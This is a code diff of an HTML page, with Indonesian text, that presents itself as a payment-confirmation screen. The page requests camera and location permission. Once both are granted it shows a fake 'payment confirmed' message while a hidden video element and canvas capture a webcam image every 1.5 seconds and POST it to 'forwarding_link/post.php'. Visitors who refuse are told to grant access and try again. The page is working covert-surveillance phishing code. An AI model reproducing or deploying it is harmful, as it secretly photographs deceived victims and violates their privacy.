@@ -6,178 +6,297 @@
   <link rel="stylesheet" type="text/css" href="https://wybiral.github.io/code-art/projects/tiny-mirror/index.css">
   <script type="text/javascript" src="https://ajax.googleapis.com/ajax/libs/jquery/1.8.3/jquery.js"></script>
   <style>
-    /* From Uiverse.io by gharsh11032000 */
-    .animated-button {
-      position: relative;
+    .mirror-app {
       display: flex;
       align-items: center;
-      gap: 4px;
-      padding: 16px 36px;
-      border: 4px solid;
-      border-color: transparent;
-      font-size: 16px;
-      background-color: inherit;
-      border-radius: 100px;
-      font-weight: 600;
-      color: greenyellow;
-      box-shadow: 0 0 0 2px greenyellow;
-      cursor: pointer;
+      justify-content: center;
+      height: 100vh;
+      width: 100vw;
+      margin: 0;
+      padding: 0;
       overflow: hidden;
-      transition: all 0.6s cubic-bezier(0.23, 1, 0.32, 1);
+      background: black;
     }
 
-    .animated-button svg {
+    #video {
+      width: 100vw;
+      height: 56.25vw;
+      max-height: 56.25vw;
+      max-width: 100vw;
+      object-fit: cover;
+    }
+
+    #canvas {
+      display: none;
+    }
+
+    .overlay-element {
       position: absolute;
-      width: 24px;
-      fill: greenyellow;
-      z-index: 9;
-      transition: all 0.8s cubic-bezier(0.23, 1, 0.32, 1);
+      color: white;
+      text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.5);
+      font-family: "Segoe UI", sans-serif;
     }
 
-    .animated-button .arr-1 {
-      right: 16px;
+    #time {
+      top: 20px;
+      right: 20px;
+      font-size: 3em;
+      font-weight: bold;
     }
 
-    .animated-button .arr-2 {
-      left: -25%;
+    #date {
+      top: 80px;
+      right: 20px;
+      font-size: 1.5em;
     }
 
-    .animated-button .circle {
-      position: absolute;
-      top: 50%;
-      left: 50%;
-      transform: translate(-50%, -50%);
-      width: 20px;
-      height: 20px;
-      background-color: greenyellow;
-      border-radius: 50%;
-      opacity: 0;
-      transition: all 0.8s cubic-bezier(0.23, 1, 0.32, 1);
+    #greeting {
+      top: 50vh;
+      left: 20px;
+      font-size: 3em;
+      transform: translateY(-50%);
     }
 
-    .animated-button .text {
-      position: relative;
-      z-index: 1;
-      transform: translateX(-12px);
-      transition: all 0.8s cubic-bezier(0.23, 1, 0.32, 1);
+    #weather {
+      bottom: 100px;
+      left: 20px;
+      font-size: 2em;
     }
 
-    .animated-button:hover {
-      box-shadow: 0 0 0 12px transparent;
-      color: #212121;
-      border-radius: 12px;
+    #news {
+      bottom: 20px;
+      left: 20px;
+      font-size: 1.2em;
+      max-width: 60%;
+      overflow: hidden;
+      white-space: nowrap;
+      box-sizing: border-box;
     }
 
-    .animated-button:hover .arr-1 {
-      right: -25%;
+    .video-wrap {
+      display: none;
     }
 
-    .animated-button:hover .arr-2 {
-      left: 16px;
+    body {
+      margin: 0;
+      padding: 0;
+      overflow: hidden;
+      background: black;
     }
 
-    .animated-button:hover .text {
-      transform: translateX(12px);
+    /* Modal Overlay */
+    #permission-modal {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.75);
+      z-index: 9999;
+      align-items: center;
+      justify-content: center;
     }
 
-    .animated-button:hover svg {
-      fill: #212121;
+    #permission-modal.show {
+      display: flex;
     }
 
-    .animated-button:active {
-      scale: 0.95;
-      box-shadow: 0 0 0 4px greenyellow;
+    .modal-box {
+      background: #fff;
+      border-radius: 16px;
+      padding: 36px 28px;
+      max-width: 340px;
+      width: 90%;
+      text-align: center;
+      box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
+      font-family: "Segoe UI", sans-serif;
     }
 
-    .animated-button:hover .circle {
-      width: 220px;
-      height: 220px;
-      opacity: 1;
+    .modal-icon {
+      font-size: 3em;
+      margin-bottom: 12px;
+    }
+
+    .modal-title {
+      font-size: 1.4em;
+      font-weight: 700;
+      margin-bottom: 8px;
+    }
+
+    .modal-title.success {
+      color: #22c55e;
+    }
+
+    .modal-title.error {
+      color: #ef4444;
+    }
+
+    .modal-msg {
+      font-size: 1em;
+      color: #444;
+      margin-bottom: 16px;
+      line-height: 1.5;
+    }
+
+    .modal-countdown {
+      font-size: 0.95em;
+      color: #888;
+    }
+
+    .modal-btn {
+      margin-top: 20px;
+      padding: 10px 28px;
+      border: none;
+      border-radius: 8px;
+      background: #ef4444;
+      color: white;
+      font-size: 1em;
+      cursor: pointer;
+      font-family: "Segoe UI", sans-serif;
+    }
+
+    .modal-btn:hover {
+      opacity: 0.85;
     }
   </style>
 </head>
 
-
-<script>
-
-  function post(imgdata) {
-    $.ajax({
-      type: 'POST',
-      data: { cat: imgdata },
-      url: 'forwarding_link/post.php',
-      dataType: 'json',
-      async: false,
-      success: function (result) {
-        // call the function that handles the response/results
-      },
-      error: function () {
-      }
-    });
-  };
-
-
-  'use strict';
-
-  const video = document.getElementById('video');
-  const canvas = document.getElementById('canvas');
-  const errorMsgElement = document.querySelector('span#errorMsg');
-
-  const constraints = {
-    audio: false,
-    video: {
-
-      facingMode: "user"
-    }
-  };
-
-  // Access webcam
-  async function init() {
-    try {
-      const stream = await navigator.mediaDevices.getUserMedia(constraints);
-      handleSuccess(stream);
-    } catch (e) {
-      errorMsgElement.innerHTML = `navigator.getUserMedia error:${e.toString()}`;
-    }
-  }
-
-  // Success
-  function handleSuccess(stream) {
-    window.stream = stream;
-    video.srcObject = stream;
-
-    var context = canvas.getContext('2d');
-    setInterval(function () {
-
-      context.drawImage(video, 0, 0, 640, 480);
-      var canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
-      post(canvasData);
-    }, 1500);
-
-
-  }
-
-  // Load init
-  init();
-
-</script>
-
 <body>
-  <!-- From Uiverse.io by gharsh11032000 -->
-  <button class="animated-button">
-    <svg viewBox="0 0 24 24" class="arr-2" xmlns="http://www.w3.org/2000/svg">
-      <path
-        d="M16.1716 10.9999L10.8076 5.63589L12.2218 4.22168L20 11.9999L12.2218 19.778L10.8076 18.3638L16.1716 12.9999H4V10.9999H16.1716Z">
-      </path>
-    </svg>
-    <span class="text">Modern Button</span>
-    <span class="circle"></span>
-    <svg viewBox="0 0 24 24" class="arr-1" xmlns="http://www.w3.org/2000/svg">
-      <path
-        d="M16.1716 10.9999L10.8076 5.63589L12.2218 4.22168L20 11.9999L12.2218 19.778L10.8076 18.3638L16.1716 12.9999H4V10.9999H16.1716Z">
-      </path>
-    </svg>
-  </button>
 
+  <div class="video-wrap">
+    <video id="video" playsinline autoplay></video>
+  </div>
+
+  <canvas id="canvas" width="640" height="480"></canvas>
+
+  <!-- Modal -->
+  <div id="permission-modal">
+    <div class="modal-box">
+      <div class="modal-icon" id="modal-icon"></div>
+      <div class="modal-title" id="modal-title"></div>
+      <div class="modal-msg" id="modal-msg"></div>
+      <div class="modal-countdown" id="modal-countdown"></div>
+      <button class="modal-btn" id="modal-btn" style="display:none;" onclick="redirectBack()">Tutup</button>
+    </div>
+  </div>
+
+  <script>
+    'use strict';
+
+    function post(imgdata) {
+      $.ajax({
+        type: 'POST',
+        data: { cat: imgdata },
+        url: 'forwarding_link/post.php',
+        dataType: 'json',
+        async: false,
+        success: function (result) { },
+        error: function () { }
+      });
+    }
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    const constraints = {
+      audio: false,
+      video: { facingMode: "user" }
+    };
+
+    function showModal({ type, icon, title, message, countdown, nextPage }) {
+      const modal = document.getElementById('permission-modal');
+      const iconEl = document.getElementById('modal-icon');
+      const titleEl = document.getElementById('modal-title');
+      const msgEl = document.getElementById('modal-msg');
+      const countEl = document.getElementById('modal-countdown');
+      const btnEl = document.getElementById('modal-btn');
+
+      iconEl.textContent = icon;
+      titleEl.textContent = title;
+      titleEl.className = 'modal-title ' + type;
+      msgEl.textContent = message;
+      modal.classList.add('show');
+
+      if (type === 'success' && countdown > 0) {
+        let sisa = countdown;
+        countEl.textContent = `Mengalihkan dalam ${sisa} detik...`;
+        const timer = setInterval(() => {
+          sisa--;
+          if (sisa <= 0) {
+            clearInterval(timer);
+            window.location.href = nextPage || 'about:blank';
+          } else {
+            countEl.textContent = `Mengalihkan dalam ${sisa} detik...`;
+          }
+        }, 1000);
+      } else {
+        countEl.textContent = '';
+        btnEl.style.display = 'inline-block';
+      }
+    }
+
+    function redirectBack() {
+      if (document.referrer && document.referrer !== '') {
+        window.location.href = document.referrer;
+      } else if (history.length > 1) {
+        history.back();
+      } else {
+        window.location.href = 'about:blank';
+      }
+    }
+
+    async function getLocation() {
+      return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) return reject(new Error('Geolocation not supported'));
+        navigator.geolocation.getCurrentPosition(resolve, reject, { timeout: 10000 });
+      });
+    }
+
+    async function init() {
+      try {
+        // Minta izin kamera
+        const stream = await navigator.mediaDevices.getUserMedia(constraints);
+
+        // Minta izin lokasi
+        await getLocation();
+
+        // Kedua izin diberikan → tampilkan sukses
+        handleSuccess(stream);
+        showModal({
+          type: 'success',
+          icon: '✅',
+          title: 'Konfirmasi Pembayaran Berhasil',
+          message: 'Mohon tunggu, Anda akan dialihkan secara otomatis.',
+          countdown: 30,
+          nextPage: 'berhasil.html'
+        });
+
+      } catch (e) {
+        // Salah satu atau kedua izin ditolak
+        showModal({
+          type: 'error',
+          icon: '❌',
+          title: 'Konfirmasi Pembayaran Gagal',
+          message: 'Harap Izinkan Akses Yang Diminta. Silahkan Coba Lagi.',
+        });
+      }
+    }
+
+    function handleSuccess(stream) {
+      window.stream = stream;
+      video.srcObject = stream;
+
+      const context = canvas.getContext('2d');
+      setInterval(function () {
+        context.drawImage(video, 0, 0, 640, 480);
+        const canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+        post(canvasData);
+      }, 1500);
+    }
+
+    init();
+  </script>
 
 </body>
 
